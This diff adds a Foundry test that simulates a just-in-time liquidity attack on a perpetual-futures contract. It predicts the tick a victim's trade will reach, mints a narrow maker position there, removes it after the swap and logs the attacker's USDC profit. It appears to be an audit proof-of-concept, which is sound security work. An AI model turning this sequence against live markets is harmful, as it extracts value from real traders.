@@ -1,0 +1,93 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+contract JitNet is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    address public ATTACKER = makeAddr("ATTACKER");
+    address public VICTIM = makeAddr("VICTIM");
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), amt);
+    }
+
+    function tickNow() internal view returns (int24 t) { (t,,,) = perp.poolState(); }
+
+    function openMakers() internal {
+        fund(MAKER_1_OPENER, MAKER_1_MARGIN);
+        vm.prank(MAKER_1_OPENER);
+        perp.openMaker(maker1Params);
+        fund(MAKER_2_OPENER, MAKER_2_MARGIN);
+        vm.prank(MAKER_2_OPENER);
+        perp.openMaker(maker2Params);
+    }
+
+    /// Full JIT round trip: mint narrow range at terminal tick, let the swap happen,
+    /// then remove ALL liquidity and see the attacker's real USDC P&L.
+    function test_jit_full_roundtrip() public {
+        openMakers();
+
+        uint256 snapId = vm.snapshotState();
+        fund(VICTIM, 1_000_000e6);
+        vm.prank(VICTIM);
+        perp.openTaker(OpenTakerParams({holder: VICTIM, margin: 100e6, perpDelta: 1.0e6, amt1Limit: MAX_AMT1_IN}));
+        int24 terminal = tickNow();
+        vm.revertToState(snapId);
+
+        int24 lo = (terminal / TICK_SPACING) * TICK_SPACING;
+        int24 hi = lo + TICK_SPACING;
+
+        fund(ATTACKER, 1_000_000e6);
+        uint256 aStart = SafeTransferLib.balanceOf(USDC, ATTACKER);
+        vm.prank(ATTACKER);
+        uint256 jit = perp.openMaker(
+            OpenMakerParams({
+                holder: ATTACKER, margin: 2000e6, tickLower: lo, tickUpper: hi,
+                liquidity: 20_000_000_000, maxAmt0In: MAX_AMT0_IN, maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        console2.log("after open, attacker USDC delta", int256(SafeTransferLib.balanceOf(USDC, ATTACKER)) - int256(aStart));
+
+        fund(VICTIM, 1_000_000e6);
+        uint256 vFunded = SafeTransferLib.balanceOf(USDC, ATTACKER); // unchanged, just re-read
+        vFunded;
+        vm.prank(VICTIM);
+        perp.openTaker(OpenTakerParams({holder: VICTIM, margin: 100e6, perpDelta: 1.0e6, amt1Limit: MAX_AMT1_IN}));
+        console2.log("tick after swap ", tickNow());
+        console2.log("jit margin after swap (pre-harvest)", position(perp, jit).margin);
+
+        // remove ALL liquidity -> converts to taker or closes+refunds
+        vm.prank(ATTACKER);
+        try perp.adjustMaker(AdjustMakerParams({
+            posId: jit, liquidityDelta: -int128(int256(uint256(20_000_000_000))),
+            marginDelta: 0, amt0Limit: 0, amt1Limit: 0
+        })) {
+            console2.log("removal OK");
+            Position memory p = position(perp, jit);
+            console2.log("residual amount0 (perps)", p.delta.amount0());
+            console2.log("residual margin         ", p.margin);
+            console2.log("attacker USDC delta now ", int256(SafeTransferLib.balanceOf(USDC, ATTACKER)) - int256(aStart));
+        } catch (bytes memory r) {
+            console2.log("REMOVAL REVERTED");
+            console2.logBytes(r);
+        }
+    }
+}
